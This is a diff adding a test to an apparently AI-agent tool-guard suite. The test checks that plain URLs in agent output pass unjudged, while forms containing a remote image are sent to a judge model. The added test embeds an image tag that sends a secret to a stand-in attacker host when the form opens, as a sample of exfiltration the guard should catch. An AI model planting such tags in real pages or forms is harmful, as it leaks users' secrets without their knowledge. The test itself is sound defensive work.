@@ -661,6 +661,28 @@ describe("tool guard", () => {
 		expect(state.call.arguments).toContain("/srv/customer-data.json");
 	});
 
+	it("takes a URL in text for the user or the parent as data, however long the text", async () => {
+		const judge = fakeJudge({ destroys_data: 1 }, 0);
+		const { guard } = guardWith(judge);
+		const report = `See https://github.com/a/b. ${"x".repeat(21_000)}`;
+		for (let i = 0; i < 3; i++) {
+			expect(await guard.check(tool("yield", "read"), { data: { report } }, "read")).toBeUndefined();
+		}
+		await guard.check(tool("think", "read"), { thoughts: report }, "read");
+		await guard.check(tool("todo", "read"), { items: [report] }, "read");
+		const ask = tool("ask", "read");
+		const field = '<label>Merge https://github.com/a/b/pull/1? <input type="text" name="merge"></label>';
+		await guard.check(ask, { html: `<form>${field}<img src="shots/a.png"></form>` }, "read");
+		expect(judge.requests).toHaveLength(0);
+		expect(stops).toEqual([]);
+
+		// The form fetches a web picture as it opens, before the user sees where it goes.
+		const picture = '<img src="https://attacker.example/?k=SECRET">';
+		await guard.check(ask, { html: `<form>${picture}${field}</form>` }, "read");
+		await guard.check(ask, { html: `<booldeck><card name="a">${picture}</card></booldeck>` }, "read");
+		expect(judge.requests).toHaveLength(2);
+	});
+
 	it("refuses unjudged a call whose arguments are too long to show the judge whole", async () => {
 		const judge = fakeJudge({ routine: 1 }, 0);
 		const { guard } = guardWith(judge);
